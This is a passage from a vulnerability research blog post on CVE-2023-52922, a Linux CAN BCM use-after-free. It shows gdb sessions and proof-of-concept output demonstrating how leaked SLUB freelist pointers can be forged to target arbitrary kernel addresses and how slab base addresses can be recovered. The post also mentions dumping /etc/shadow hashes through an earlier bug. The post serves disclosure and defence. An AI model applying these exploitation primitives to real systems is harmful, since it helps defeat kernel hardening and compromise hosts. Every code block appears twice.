+The last encoded freelist pointer points to the end of the freelist, a `NULL` value, making the encoding operation in `freelist_ptr()` to be evaluated as:
+
+C
+
+```
+ 363 static inline void *freelist_ptr(const struct kmem_cache *s, void *ptr,         
+ 364                                  unsigned long ptr_addr)
+ 365 {                                                                               
+ 366 #ifdef CONFIG_SLAB_FREELIST_HARDENED                                            
+ 367         /*                                                                      
+ 368          * When CONFIG_KASAN_SW/HW_TAGS is enabled, ptr_addr might be tagged.   
+ 369          * Normally, this doesn't cause any issues, as both set_freepointer()   
+ 370          * and get_freepointer() are called with a pointer with the same tag.   
+ 371          * However, there are some issues with CONFIG_SLUB_DEBUG code. For      
+ 372          * example, when __free_slub() iterates over objects in a cache, it     
+ 373          * passes untagged pointers to check_object(). check_object() in turns  
+ 374          * calls get_freepointer() with an untagged pointer, which causes the   
+ 375          * freepointer to be restored incorrectly.                              
+ 376          */                                                                     
+ 377         return (void *)((unsigned long)ptr ^ s->random ^                        
+ 378                         swab((unsigned long)kasan_reset_tag((void *)ptr_addr)));
+ 379 #else                                                                           
+ 380         return ptr;                                                             
+ 381 #endif                                                                          
+ 382 }
+```
+
+```
+ 363 static inline void *freelist_ptr(const struct kmem_cache *s, void *ptr,         
+ 364                                  unsigned long ptr_addr)
+ 365 {                                                                               
+ 366 #ifdef CONFIG_SLAB_FREELIST_HARDENED                                            
+ 367         /*                                                                      
+ 368          * When CONFIG_KASAN_SW/HW_TAGS is enabled, ptr_addr might be tagged.   
+ 369          * Normally, this doesn't cause any issues, as both set_freepointer()   
+ 370          * and get_freepointer() are called with a pointer with the same tag.   
+ 371          * However, there are some issues with CONFIG_SLUB_DEBUG code. For      
+ 372          * example, when __free_slub() iterates over objects in a cache, it     
+ 373          * passes untagged pointers to check_object(). check_object() in turns  
+ 374          * calls get_freepointer() with an untagged pointer, which causes the   
+ 375          * freepointer to be restored incorrectly.                              
+ 376          */                                                                     
+ 377         return (void *)((unsigned long)ptr ^ s->random ^                        
+ 378                         swab((unsigned long)kasan_reset_tag((void *)ptr_addr)));
+ 379 #else                                                                           
+ 380         return ptr;                                                             
+ 381 #endif                                                                          
+ 382 }
+```
+
+ShellSession
+
+```
+encoded = ptr ^ random ^ swab(ptr_addr)
+encoded = NULL ^ random ^ swab(ptr_addr)
+encoded = random ^ swab(ptr_addr)
+```
+
+```
+encoded = ptr ^ random ^ swab(ptr_addr)
+encoded = NULL ^ random ^ swab(ptr_addr)
+encoded = random ^ swab(ptr_addr)
+```
+
+Therefore, considering the variable target below as an arbitrary kernel address, the leaked encoded freelist pointer can be used as follows:
+
+ShellSession
+
+```
+crafted = target ^ encoded
+crafted = target ^ (random ^ swab(ptr_addr))
+crafted = target ^ random ^ swab(ptr_addr)
+```
+
+```
+crafted = target ^ encoded
+crafted = target ^ (random ^ swab(ptr_addr))
+crafted = target ^ random ^ swab(ptr_addr)
+```
+
+So, using the last encoded freelist pointer of the slab from the previous section, decoding it, we have:
+
+ShellSession
+
+```
+(gdb) p/x 0x96f218f5647a38ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529be00 + 256)
+$27 = 0x0
+(gdb)
+```
+
+```
+(gdb) p/x 0x96f218f5647a38ac ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529be00 + 256)
+$27 = 0x0
+(gdb)
+```
+
+Thus, `XORing` the last encoded freelist pointer with an arbitrary address results in a crafted encoded freelist pointer that decodes to the arbitrary address:
+
+ShellSession
+
+```
+(gdb) p/x 0x96f218f5647a38ac ^ 0x4433221144332211
+$28 = 0xd2c13ae420491abd
+(gdb) p 0xd2c13ae420491abd ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529be00 + 256)
+$29 = 0x4433221144332211
+(gdb)
+```
+
+```
+(gdb) p/x 0x96f218f5647a38ac ^ 0x4433221144332211
+$28 = 0xd2c13ae420491abd
+(gdb) p 0xd2c13ae420491abd ^ 0x964d31f0e4f2c753 ^ swab64(0xffff88800529be00 + 256)
+$29 = 0x4433221144332211
+(gdb)
+```
+
+This shows the impact of leaking an encoded freelist pointer, as already highlighted by [[6]](#%5B6%5D) and [[7]](#%5B7%5D). Again, if combined with other vulnerabilities that allows overwriting the encoded freelist pointer of an object, this information disclosure could be leveraged to ease the compromise of the system.
+
+##### Impact of the missing bits
+
+As the vulnerability divides the encoded freelist pointer by 1000, the result leaked to the user might have some different bits. This fact shifts the object a bit, as shown below. The example shown is from a different slab than the one shown earlier. It contains the encoded freelist pointer of the last object from the freelist (0x5cba827c7fc28c20), as leaked to the user, the random value used by the cache (0x5ccf0a44fe4a7268), and the address of the object that contains the encoded freelist pointer (0xffff888138887400), added by the freelist pointer offset (256). The address 0x4433221144332211 is an example of an arbitrary kernel address that an attacker would like to craft an encoded freelist pointer that decodes to.
+
+ShellSession
+
+```
+(gdb) print/x (0x5cba827c7fc28c20 ^ 0x4433221144332211) ^ 0x5ccf0a44fe4a7268 ^ swab64(0xffff888138887400 + 256) 
+$120 = 0x44332211443323a6 
+(gdb) print/d 0x44332211443323a6 - 0x4433221144332211
+$121 = 405
+(gdb) print/x 0x44332211443323a6 - 0x4433221144332211
+$222 = 0x195
+(gdb)
+```
+
+```
+(gdb) print/x (0x5cba827c7fc28c20 ^ 0x4433221144332211) ^ 0x5ccf0a44fe4a7268 ^ swab64(0xffff888138887400 + 256) 
+$120 = 0x44332211443323a6 
+(gdb) print/d 0x44332211443323a6 - 0x4433221144332211
+$121 = 405
+(gdb) print/x 0x44332211443323a6 - 0x4433221144332211
+$222 = 0x195
+(gdb)
+```
+
+As can be seen above, the arbitrary address might be shifted slightly if an encoded freelist pointer is overwritten based on the leaked encoded freelist pointer. However, a potential exploit could consider this and still combine it with other primitives. In certain conditions, we observed that the leaked value remains unchanged, retaining its original value after the division. This results in the exact encoded freelist pointer being recovered. In theory, this should not be an impeding factor for this primitive not to be used.
+
+### leaking the base address of the slab
+
+The second result allows to leak SLUB objects’ addresses. This is derived from another attack. When the last encoded freelist pointer is XORed with any other encoded freelist pointer from the same slab, the result is similar to the SLUB objects’ addresses. Sometimes, we obtain the exact address of an object. Below is the result of this XOR operation printed out by the proof of concept before normalization.
+
+ShellSession
+
+```
+Leaked slab address: 0xffe39b8de807c710
+Leaked slab address: 0xffe59b8de807d220
+Leaked slab address: 0xffef9b8de807d8c0
+Leaked slab address: 0xfffb9b8de807d070
+Leaked slab address: 0xffe99b8de807db78
+Leaked slab address: 0xffed9b8de8002968
+Leaked slab address: 0xffe19b8de807d5c0
+Leaked slab address: 0xfff39b8de807d178
+Leaked slab address: 0xffeb9b8de807cef8
+Leaked slab address: 0xfffd9b8de8002b50
+Leaked slab address: 0xfff59b8de807c0d0
+Leaked slab address: 0xfff79b8de807ce78
+Leaked slab address: 0xffe79b8de807c868
+Leaked slab address: 0xfff19b8de807df98
+Leaked slab address: 0xfff99b8de807c158
+```
+
+```
+Leaked slab address: 0xffe39b8de807c710
+Leaked slab address: 0xffe59b8de807d220
+Leaked slab address: 0xffef9b8de807d8c0
+Leaked slab address: 0xfffb9b8de807d070
+Leaked slab address: 0xffe99b8de807db78
+Leaked slab address: 0xffed9b8de8002968
+Leaked slab address: 0xffe19b8de807d5c0
+Leaked slab address: 0xfff39b8de807d178
+Leaked slab address: 0xffeb9b8de807cef8
+Leaked slab address: 0xfffd9b8de8002b50
+Leaked slab address: 0xfff59b8de807c0d0
+Leaked slab address: 0xfff79b8de807ce78
+Leaked slab address: 0xffe79b8de807c868
+Leaked slab address: 0xfff19b8de807df98
+Leaked slab address: 0xfff99b8de807c158
+```
+
+If we compare the result printed out by the proof of concept with the addresses from the slab below, we can see that the difference is small and trivially recoverable.
+
+ShellSession
+
+```
+(gdb) printkmemcachecpu 0 0x37140 
+Object: 0xffff9b8df9e37140 
+Freelist: 0xffff9b8de807c200 
+TID: 10712457216 
+Slab: 0xffffef7c44a01f00 
+Partial: 0xffffef7c44c05e80 
+Freelist pointer: 0xffff9b8de807c200 
+Freelist pointer: 0xffff9b8de807ca00 
+Freelist pointer: 0xffff9b8de807dc00 
+Freelist pointer: 0xffff9b8de807cc00 
+Freelist pointer: 0xffff9b8de807ce00 
+Freelist pointer: 0xffff9b8de807c600 
+Freelist pointer: 0xffff9b8de807d000 
+Freelist pointer: 0xffff9b8de807c800 
+Freelist pointer: 0xffff9b8de807da00 
+Freelist pointer: 0xffff9b8de807d600 
+Freelist pointer: 0xffff9b8de807d200 
+Freelist pointer: 0xffff9b8de807c000 
+Freelist pointer: 0xffff9b8de807d400 
+Freelist pointer: 0xffff9b8de807de00 
+Freelist pointer: 0xffff9b8de807d800
+Freelist pointer: 0xffff9b8de807c400 
+Freelist count: 16 
+(gdb)
+```
+
+```
+(gdb) printkmemcachecpu 0 0x37140 
+Object: 0xffff9b8df9e37140 
+Freelist: 0xffff9b8de807c200 
+TID: 10712457216 
+Slab: 0xffffef7c44a01f00 
+Partial: 0xffffef7c44c05e80 
+Freelist pointer: 0xffff9b8de807c200 
+Freelist pointer: 0xffff9b8de807ca00 
+Freelist pointer: 0xffff9b8de807dc00 
+Freelist pointer: 0xffff9b8de807cc00 
+Freelist pointer: 0xffff9b8de807ce00 
+Freelist pointer: 0xffff9b8de807c600 
+Freelist pointer: 0xffff9b8de807d000 
+Freelist pointer: 0xffff9b8de807c800 
+Freelist pointer: 0xffff9b8de807da00 
+Freelist pointer: 0xffff9b8de807d600 
+Freelist pointer: 0xffff9b8de807d200 
+Freelist pointer: 0xffff9b8de807c000 
+Freelist pointer: 0xffff9b8de807d400 
+Freelist pointer: 0xffff9b8de807de00 
+Freelist pointer: 0xffff9b8de807d800
+Freelist pointer: 0xffff9b8de807c400 
+Freelist count: 16 
+(gdb)
+```
+
+The different bits from the base of the addresses (`0xffe39b8de807cXXX` and `0xffff9b8de807cXXX`) are trivial to recover, as we know the addresses start with `0xffff` even when KASLR is enabled. The last 12 bits are not needed to recover the slab objects’ addresses because we know the size of the objects and the alignment. As the objects are 512 (`0x200`) bytes, we fix the base of the addresses with `0xffff`, zero out the last 12 bits, and take a dynamic approach to choose an address as the base virtual address of the slab. A dynamic approach is needed because sometimes the extremes (smallest and greatest) are outside of the range of slab addresses, invaliding the attack. After this, we generate the list of objects. For this attack to be possible, we only need the base address of the slab. With this, we can predict all objects addresses. The result of the proof of concept is shown below.
+
+ShellSession
+
+```
+slab[0] =	0xffff9b8de807c000
+slab[1] =	0xffff9b8de807c200
+slab[2] =	0xffff9b8de807c400
+slab[3] =	0xffff9b8de807c600
+slab[4] =	0xffff9b8de807c800
+slab[5] =	0xffff9b8de807ca00
+slab[6] =	0xffff9b8de807cc00
+slab[7] =	0xffff9b8de807ce00
+slab[8] =	0xffff9b8de807d000
+slab[9] =	0xffff9b8de807d200
+slab[10] =	0xffff9b8de807d400
+slab[11] =	0xffff9b8de807d600
+slab[12] =	0xffff9b8de807d800
+slab[13] =	0xffff9b8de807da00
+slab[14] =	0xffff9b8de807dc00
+slab[15] =	0xffff9b8de807de00
+```
+
+```
+slab[0] =	0xffff9b8de807c000
+slab[1] =	0xffff9b8de807c200
+slab[2] =	0xffff9b8de807c400
+slab[3] =	0xffff9b8de807c600
+slab[4] =	0xffff9b8de807c800
+slab[5] =	0xffff9b8de807ca00
+slab[6] =	0xffff9b8de807cc00
+slab[7] =	0xffff9b8de807ce00
+slab[8] =	0xffff9b8de807d000
+slab[9] =	0xffff9b8de807d200
+slab[10] =	0xffff9b8de807d400
+slab[11] =	0xffff9b8de807d600
+slab[12] =	0xffff9b8de807d800
+slab[13] =	0xffff9b8de807da00
+slab[14] =	0xffff9b8de807dc00
+slab[15] =	0xffff9b8de807de00
+```
+
+We obtained the list of addresses from the current slab in use from CPU 0 of the kmalloc-512 cache. The proof of concept works reliably.
+
+ShellSession
+
+```
+[root@almalinux95research CVE-2023-52922]# ./exploit
+Leaked last freelist encoded pointer: 0xc2d2d5429e43d488
+
+slab[0] = 0xffff9b8de8045000
+slab[1] = 0xffff9b8de8045200
+slab[2] = 0xffff9b8de8045400
+slab[3] = 0xffff9b8de8045600
+slab[4] = 0xffff9b8de8045800
+slab[5] = 0xffff9b8de8045a00
+slab[6] = 0xffff9b8de8045c00
+slab[7] = 0xffff9b8de8045e00
+slab[8] = 0xffff9b8de8046000
+slab[9] = 0xffff9b8de8046200
+slab[10] = 0xffff9b8de8046400
+slab[11] = 0xffff9b8de8046600
+slab[12] = 0xffff9b8de8046800
+slab[13] = 0xffff9b8de8046a00
+slab[14] = 0xffff9b8de8046c00
+slab[15] = 0xffff9b8de8046e00
+[root@almalinux95research CVE-2023-52922]#
+```
+
+```
+[root@almalinux95research CVE-2023-52922]# ./exploit
+Leaked last freelist encoded pointer: 0xc2d2d5429e43d488
+
+slab[0] = 0xffff9b8de8045000
+slab[1] = 0xffff9b8de8045200
+slab[2] = 0xffff9b8de8045400
+slab[3] = 0xffff9b8de8045600
+slab[4] = 0xffff9b8de8045800
+slab[5] = 0xffff9b8de8045a00
+slab[6] = 0xffff9b8de8045c00
+slab[7] = 0xffff9b8de8045e00
+slab[8] = 0xffff9b8de8046000
+slab[9] = 0xffff9b8de8046200
+slab[10] = 0xffff9b8de8046400
+slab[11] = 0xffff9b8de8046600
+slab[12] = 0xffff9b8de8046800
+slab[13] = 0xffff9b8de8046a00
+slab[14] = 0xffff9b8de8046c00
+slab[15] = 0xffff9b8de8046e00
+[root@almalinux95research CVE-2023-52922]#
+```
+
+## COMMON PATTERN
+
+This blog post also highlights a typical pattern that had been happening in the CAN BCM subsystem. The vulnerability discussed in this blog post is not the first UAF affecting the proc entry of the subsystem. Another one was fixed some time ago:
+
+can: bcm: fix warning in bcm_connect/proc_register  
+[https://github.com/torvalds/linux/commit/deb507f91f1adbf64317ad24ac46c56eeccfb754](https://github.com/torvalds/linux/commit/deb507f91f1adbf64317ad24ac46c56eeccfb754)
+
+The issue above is well known to us. We identified that it had not been backported to Red Hat Enterprise Linux 7 and derivatives around 2020, and they remained vulnerable for 4 years after the issue was patched on upstream. This one has different characteristics and allows reliable arbitrary kernel memory read in specific situations, although in a noisy way. This could be abused to read privileged files from the root user, like `/etc/shadow`, and even read memory from the kernel and other user processes. Our clients obtained this intelligence, including a reliable proof of concept demonstrating the impact of the vulnerability. The proof of concept dumped the hashes of the system’s root user and the root user of the MySQL database.
+
+The vulnerability discussed in this blog post was fixed almost 8 years after the first use-after-free read involved with proc entries in the subsystem was patched. As the commit that introduces the vulnerability discussed in this blog post is the commit that introduces the subsystem, it means the fix for the first issue in the subsystem did not address the root cause, still allowing use-after-free issues since the introduction of the subsystem.
+
+We had to postpone the publication of this blog post because we found two vulnerabilities in the CAN BCM subsystem while reviewing it. We confirmed the patch for the vulnerability discussed in this blog post does not fix the vulnerability. We could still trigger use-after-free read in the proc entry of the CAN BCM protocol. In addition, we identified an out-of-bounds read. In the proof of concept written to confirm it, it naturally leaked struct page addresses. Interestingly, these findings confirmed the point raised by this section of a common pattern affecting the CAN BCM subsystem. Fortunately, we identified the vulnerabilities before publishing the blog post.
+
+We reported the new vulnerabilities upstream, which were already fixed and backported to stable and LTS kernels, and soon, the Linux distributions should be getting the fixes. The latest issues are identified by CVE-2025-38003 [[8]](#%5B8%5D)[[9]](#%5B9%5D) and CVE-2025-38004 [[10]](#%5B10%5D)[[11]](#%5B11%5D). We will also write a blog post about them, showing the context they were found and discussing the technical details.
+
+## Conclusion
+
+Although there are several constraints to abusing this vulnerability to achieve a more interesting kernel information disclosure reliably and cleanly, it can reliably leak kernel information that is useful to bypass security mitigations and improve exploit reliability. We weren’t able to leak the random value used by the cache within the time allocated for this project, but we do not discard this possibility. If this is the case, the vulnerability is even more interesting for an attacker.
+
+After being fixed publicly in 2023, it remained present in several Linux distributions for several months even after we reported it. We understand this vulnerability is not critical compared with others. Nowadays, there are several issues to pay attention to, with a storm of CVEs being assigned daily and the increasing complexity of the Linux kernel that makes it hard to properly identify, understand and prioritize issues. Still, this one can reliably be used to help defeat an important security mechanism, which is a factor that we believe vendors and users should take into consideration.
+
+This vulnerability is just an example demonstrating the need to audit the systems you depend on, independent of the vendor, if you would like to improve business security, especially if you are a high-risk target. If you are a vendor, we can help you improve your products, bringing better security for your customers. We are specialists in Linux and Android security.
+
+Through our vulnerability and threat intelligence, and security research services, you will be ahead of others regarding interesting vulnerabilities, techniques, attack vectors, and much more. [Contact us](https://allelesecurity.com/contact/) and we will be delighted to help you.
+
+All the proofs of concept and materials for this research is published in our Github page at: <https://github.com/alleleintel/research/tree/master/CVE-2023-52922>.
+
+## References
+
+[1] – can: bcm: Fix UAF in bcm_proc_show()  
+<https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=55c3b96074f3f9b0aee19bf93cd71af7516582bb>
+
+[2] – can: bcm: Fix UAF in bcm_proc_show()  
+<https://github.com/torvalds/linux/commit/55c3b96074f3f9b0aee19bf93cd71af7516582bb>
+
+[3] – Red Hat Security Advisory RHSA-2025:2627  
+<https://access.redhat.com/errata/RHSA-2025:2627>
+
+[4] – Red Hat Portal Customer: CVE-2023-52922  
+<https://access.redhat.com/security/cve/cve-2023-52922>
+
+[5] – Andrey Konovalov: SLUB Internals for Exploit Developers | LSS Europe 2024  
+<https://youtu.be/XulsBDV4n3w?t=940>
+
+[6] – Bit Flipping Attacks Against Free List Pointer Obfuscation  
+<https://blog.infosectcbr.com.au/2020/04/bit-flipping-attacks-against-free-list.html>
+
+[7] – How AUTOSLAB Changes the Memory Unsafety Game  
+<https://grsecurity.net/how_autoslab_changes_the_memory_unsafety_game>
+
+[8] – CVE-2025-38003: can: bcm: add missing rcu read protection for procfs content  
+<https://lore.kernel.org/linux-cve-announce/2025060859-CVE-2025-38003-6565@gregkh/T/#u>
+
+[9] – can: bcm: add missing rcu read protection for procfs content  
+<https://github.com/torvalds/linux/commit/dac5e6249159ac255dad9781793dbe5908ac9ddb>
+
+[10] – CVE-2025-38004: can: bcm: add locking for bcm_op runtime updates  
+<https://lore.kernel.org/linux-cve-announce/2025060801-CVE-2025-38004-30d2@gregkh/T/#u>
+
+[11] – can: bcm: add locking for bcm_op runtime updates  
+<https://github.com/torvalds/linux/commit/c2aba69d0c36a496ab4f2e81e9c2b271f2693fd7>
+
+### *Related*
